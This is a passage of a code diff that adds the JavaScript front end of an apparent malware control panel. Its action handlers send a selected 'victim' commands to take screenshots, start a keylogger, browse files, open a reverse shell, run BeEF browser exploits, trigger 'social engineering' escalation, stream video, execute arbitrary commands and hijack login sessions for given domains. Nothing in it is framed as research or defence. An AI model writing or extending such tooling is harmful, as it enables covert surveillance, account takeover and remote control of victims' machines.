+                            btn.className = btn.className.replace('border-blue-500 text-blue-400', 'border-transparent text-gray-400');
+                        });
+                        e.target.className = e.target.className.replace('border-transparent text-gray-400', 'border-blue-500 text-blue-400');
+                    });
+                });
+            }
+
+            startEnhancedUpdates() {
+                // Update last update time every minute
+                setInterval(() => {
+                    document.getElementById('lastUpdate').textContent = 'Just now';
+                }, 60000);
+            }
+        }
+
+        // Enhanced Actions Controller
+        const enhancedActions = {
+            takeScreenshot() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('take_screenshot', { 
+                        victimId: window.viewer.selectedVictim 
+                    });
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            startKeylogger() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('start_keylogger', { 
+                        victimId: window.viewer.selectedVictim 
+                    });
+                    alert('Keylogger started for selected victim');
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            exploreFiles() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('explore_files', { 
+                        victimId: window.viewer.selectedVictim 
+                    });
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            reverseShell() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('reverse_shell', { 
+                        victimId: window.viewer.selectedVictim 
+                    });
+                    alert('Reverse shell initiated for selected victim');
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            beefExploit() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('beef_exploit', { 
+                        victimId: window.viewer.selectedVictim,
+                        module: 'browser_exploitation'
+                    });
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            socialEngineering() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('social_engineering', { 
+                        victimId: window.viewer.selectedVictim,
+                        technique: 'urgency_escalation'
+                    });
+                    alert('Social engineering escalation triggered');
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            refreshVictimData() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('refresh_victim', { 
+                        victimId: window.viewer.selectedVictim 
+                    });
+                }
+            },
+
+            disconnectVictim() {
+                if (window.viewer.selectedVictim) {
+                    if (confirm('Are you sure you want to disconnect this victim?')) {
+                        window.viewer.socket.emit('disconnect_victim', { 
+                            victimId: window.viewer.selectedVictim 
+                        });
+                    }
+                }
+            },
+
+            zoomIn() {
+                const img = document.getElementById('liveScreenshot');
+                const currentScale = parseFloat(img.style.transform.replace('scale(', '').replace(')', '')) || 1;
+                img.style.transform = `scale(${currentScale + 0.2})`;
+            },
+
+            zoomOut() {
+                const img = document.getElementById('liveScreenshot');
+                const currentScale = parseFloat(img.style.transform.replace('scale(', '').replace(')', '')) || 1;
+                img.style.transform = `scale(${Math.max(0.5, currentScale - 0.2)})`;
+            },
+
+            startVideo() {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('start_video_stream', { 
+                        victimId: window.viewer.selectedVictim 
+                    });
+                    alert('Video stream started for selected victim');
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            beefCommand(command) {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('beef_command', {
+                        victimId: window.viewer.selectedVictim,
+                        command: command
+                    });
+                } else {
+                    alert('Please select a victim first');
+                }
+            },
+
+            executeCommand() {
+                const commandInput = document.getElementById('commandInput');
+                const command = commandInput.value.trim();
+                
+                if (command && window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('execute_command', {
+                        victimId: window.viewer.selectedVictim,
+                        command: command
+                    });
+                    
+                    // Add command to output
+                    const output = document.getElementById('commandOutput');
+                    output.innerHTML += `<div class="text-green-400">$ ${command}</div>`;
+                    output.scrollTop = output.scrollHeight;
+                    
+                    commandInput.value = '';
+                } else if (!window.viewer.selectedVictim) {
+                    alert('Please select a victim first');
+                }
+            },
+
+            viewScreenshot(imageSrc) {
+                // Open screenshot in modal or new tab
+                window.open(imageSrc, '_blank');
+            },
+
+            hijackSession(domain) {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('hijack_session', {
+                        victimId: window.viewer.selectedVictim,
+                        domain: domain
+                    });
+                    alert(`Attempting to hijack session for ${domain}`);
+                }
+            },
+
+            testSession(domain) {
+                if (window.viewer.selectedVictim) {
+                    window.viewer.socket.emit('test_session', {
+                        victimId: window.viewer.selectedVictim,
+                        domain: domain
+                    });
+                    alert(`Testing session validity for ${domain}`);
+                }
+            }
+        };
+
+        // Initialize the enhanced dashboard when DOM is loaded
+        document.addEventListener('DOMContentLoaded', () => {
+            window.viewer = new EnhancedLiveViewer();
+        });
+    </script>
+</body>
+</html>
